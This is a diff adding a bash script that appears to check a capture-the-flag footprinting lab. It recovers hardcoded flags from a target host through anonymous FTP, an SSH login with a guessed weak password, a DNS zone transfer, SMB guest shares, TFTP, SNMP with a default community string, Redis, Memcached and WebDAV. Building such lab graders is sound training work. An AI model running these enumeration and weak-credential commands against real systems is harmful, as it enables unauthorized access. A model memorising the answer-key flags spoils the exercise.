@@ -1,0 +1,61 @@
+#!/bin/bash
+set -euo pipefail
+HOST="${TARGET_HOST:?TARGET_HOST is required}"
+
+FTP_FLAG='TTP{footprinting_ftp_4a91c2}'
+SSH_FLAG='TTP{footprinting_ssh_5e21a8}'
+DNS_FLAG='TTP{footprinting_dns_6f31c9}'
+SMB_FLAG='TTP{footprinting_smb_7b20d1}'
+RSYNC_FLAG='TTP{footprinting_rsync_2c83e5}'
+TFTP_FLAG='TTP{footprinting_tftp_93f6a1}'
+SNMP_FLAG='TTP{footprinting_snmp_3a80d2}'
+REDIS_FLAG='TTP{footprinting_redis_1c72f0}'
+MEMCACHED_FLAG='TTP{footprinting_memcached_5b84e3}'
+WEBDAV_FLAG='TTP{footprinting_webdav_8d10b4}'
+
+ftp_listing="$(curl --fail --silent --show-error "ftp://${HOST}/public/")"
+grep -Fq "$FTP_FLAG" <<<"$ftp_listing"
+echo "PASS FTP: anonymous directory enumeration"
+
+ssh_output="$(sshpass -p '123456' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PreferredAuthentications=password -o PubkeyAuthentication=no "test@${HOST}" 'cat connection-notes.txt')"
+grep -Fq "$SSH_FLAG" <<<"$ssh_output"
+echo "PASS SSH: common-credential authentication and file access"
+
+dns_output="$(dig +time=3 +tries=1 +tcp @"$HOST" AXFR northstar.ttp)"
+grep -Fq "$DNS_FLAG" <<<"$dns_output"
+echo "PASS DNS: AXFR and TXT record retrieval"
+
+smb_output="$(smbclient -N "//${HOST}/public" -c 'ls')"
+grep -Fq "$SMB_FLAG" <<<"$smb_output"
+echo "PASS SMB: guest share enumeration"
+
+rsync_output="$(rsync --list-only "rsync://${HOST}/releases/")"
+grep -Fq "$RSYNC_FLAG" <<<"$rsync_output"
+echo "PASS rsync: module listing"
+
+tmp="$(mktemp -d)"
+trap 'rm -rf "$tmp"' EXIT
+(
+  cd "$tmp"
+  tftp "$HOST" -c get network.cfg
+)
+grep -Fq "$TFTP_FLAG" "$tmp/network.cfg"
+echo "PASS TFTP: configuration retrieval"
+
+snmp_output="$(snmpwalk -v2c -c public -On -t 3 -r 1 "$HOST" .1.3.6.1.4.1.8072.1.3.2.2.1.2)"
+grep -Fq "$SNMP_FLAG" <<<"$snmp_output"
+echo "PASS SNMP: extend OID enumeration"
+
+redis_output="$(redis-cli -h "$HOST" --raw GET audit:flag)"
+grep -Fxq "$REDIS_FLAG" <<<"$redis_output"
+echo "PASS Redis: key/value retrieval"
+
+memcached_output="$(printf 'get audit_flag\r\n' | nc -w 3 "$HOST" 11211)"
+grep -Fq "$MEMCACHED_FLAG" <<<"$memcached_output"
+echo "PASS Memcached: text protocol retrieval"
+
+dav_listing="$(curl --fail --silent --show-error -X PROPFIND -H 'Depth: 1' -H 'Content-Type: application/xml' --data '<?xml version="1.0"?><propfind xmlns="DAV:"><prop><displayname/></prop></propfind>' "http://${HOST}/")"
+grep -Fq "$WEBDAV_FLAG" <<<"$dav_listing"
+echo "PASS WebDAV: PROPFIND resource enumeration"
+
+echo "FOOTPRINTING_ALL_SERVICE_FLAGS=PASS"
